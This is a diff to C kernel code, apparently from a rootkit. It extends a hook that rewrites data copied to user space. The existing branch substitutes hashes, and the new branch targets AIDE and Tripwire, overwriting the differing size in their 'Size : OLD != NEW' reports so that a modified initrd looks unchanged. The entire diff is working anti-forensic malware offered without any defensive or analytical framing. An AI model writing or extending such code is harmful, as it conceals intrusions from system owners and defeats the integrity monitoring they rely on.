@@ -140,12 +140,39 @@ notrace void bc_try_hash_subst(int fd, const char __user *ubuf, size_t count)
         hex_off = bc_find_hex64(sample, slen);
         if (hex_off >= 0) {
             copy_to_user((void __user *)ubuf + hex_off, bc_orig_hash, 64);
-            /* Replace second hash (the "NEW" side of OLD != NEW) */
-            hex_off2 = bc_find_hex64(sample + hex_off + 64,
-                                     slen - hex_off - 64);
+            hex_off2 = bc_find_hex64(sample + hex_off + 64, slen - hex_off - 64);
             if (hex_off2 >= 0)
                 copy_to_user((void __user *)ubuf + hex_off + 64 + hex_off2,
                              bc_orig_hash, 64);
+        }
+        return;
+    }
+
+    /* Format 4: AIDE "Size : <OLD> != <NEW>" — overwrite RHS with LHS so
+     * sizes appear equal, preventing AIDE from flagging the initrd as changed. */
+    if ((strncmp(current->comm, "aide",     4) == 0 ||
+         strncmp(current->comm, "tripwire", 8) == 0) &&
+        strnstr(sample, "Size", slen) && strnstr(sample, " != ", slen)) {
+        char *neq = strnstr(sample, " != ", slen);
+        char *lhs, *rhs;
+        int lhs_off, lhs_len, rhs_off, rhs_len;
+        if (neq) {
+            /* LHS number: scan right-to-left from neq */
+            lhs = neq - 1;
+            while (lhs > sample && *lhs == ' ') lhs--;
+            while (lhs > sample && *(lhs-1) >= '0' && *(lhs-1) <= '9') lhs--;
+            lhs_len = (int)((neq - 1) - lhs + 1);
+            /* skip trailing spaces */
+            while (lhs_len > 0 && lhs[lhs_len-1] == ' ') lhs_len--;
+            lhs_off = (int)(lhs - sample);
+            /* RHS number: scan left-to-right past " != " */
+            rhs = neq + 4;
+            rhs_off = (int)(rhs - sample);
+            rhs_len = 0;
+            while (rhs + rhs_len < sample + slen && rhs[rhs_len] >= '0' && rhs[rhs_len] <= '9')
+                rhs_len++;
+            if (lhs_len > 0 && rhs_len > 0 && lhs_len <= rhs_len)
+                copy_to_user((void __user *)ubuf + rhs_off, sample + lhs_off, lhs_len);
         }
     }
 }
